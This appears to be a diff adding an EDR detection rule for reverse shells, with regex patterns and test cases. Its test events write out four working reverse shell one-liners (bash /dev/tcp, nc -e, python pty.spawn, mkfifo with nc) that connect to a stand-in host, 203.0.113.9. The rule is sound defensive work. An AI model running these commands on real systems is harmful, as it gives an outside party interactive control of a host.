@@ -1,0 +1,46 @@
+id: edr-reverse-shell
+title: Reverse shell
+description: >
+  A command line matches a known reverse shell recipe, or a shell opened an outbound network
+  connection by itself. Either way a remote party is probably typing commands into this host,
+  so treat it as an active intrusion and consider isolating the host.
+severity: critical
+risk: 80
+techniques:
+  - {id: T1059.004, tactic: execution}
+  - {id: T1095, tactic: command-and-control}
+kind: stream
+detection:
+  cmdline:
+    kind: edr.process
+    action: process_start
+    process.command_line|re:
+      - "\\b(ba|z|da|k|a)?sh\\b[^|;]*/dev/(tcp|udp)/"
+      - "\\b(nc|ncat|netcat)\\b.*\\s-[a-z]*[ec]\\b"
+      - "\\bsocat\\b.*\\b(exec|system):"
+      - "\\b(python[0-9.]*|perl|ruby|php)\\b.*\\bsocket\\b.*(pty\\.spawn|/bin/(ba)?sh|subprocess|dup2)"
+      - "\\bmkfifo\\b.*\\|.*\\b(nc|ncat|netcat)\\b"
+      - "\\bsh\\s+-i\\b.*[<>]&?\\s*/dev/(tcp|udp)/"
+  shell_connect:
+    kind: edr.network
+    action: connection_open
+    network.direction: outbound
+    process: [sh, bash, dash, zsh, ash, ksh]
+  condition: cmdline or shell_connect
+tests:
+  - events:
+      - {kind: edr.process, source: agent, action: process_start, host: web1, process: bash, process.command_line: "bash -i >& /dev/tcp/203.0.113.9/4444 0>&1"}
+  - events:
+      - {kind: edr.process, source: agent, action: process_start, host: web1, process: nc, process.command_line: "nc -e /bin/sh 203.0.113.9 4444"}
+  - events:
+      - {kind: edr.process, source: agent, action: process_start, host: web1, process: python3, process.command_line: "python3 -c 'import socket,os,pty;s=socket.socket();s.connect((\"203.0.113.9\",4444));pty.spawn(\"/bin/sh\")'"}
+  - events:
+      - {kind: edr.process, source: agent, action: process_start, host: web1, process: sh, process.command_line: "sh -c 'rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 203.0.113.9 4444 >/tmp/f'"}
+  - events:
+      - {kind: edr.network, source: agent, action: connection_open, host: web1, process: bash, network.direction: outbound, dst_ip: 203.0.113.9}
+  - fires: 0
+    events:
+      - {kind: edr.process, source: agent, action: process_start, host: web1, process: curl, process.command_line: "curl -s https://example.com/health"}
+  - fires: 0
+    events:
+      - {kind: edr.network, source: agent, action: connection_open, host: web1, process: ssh, network.direction: outbound, dst_ip: 10.0.0.5}
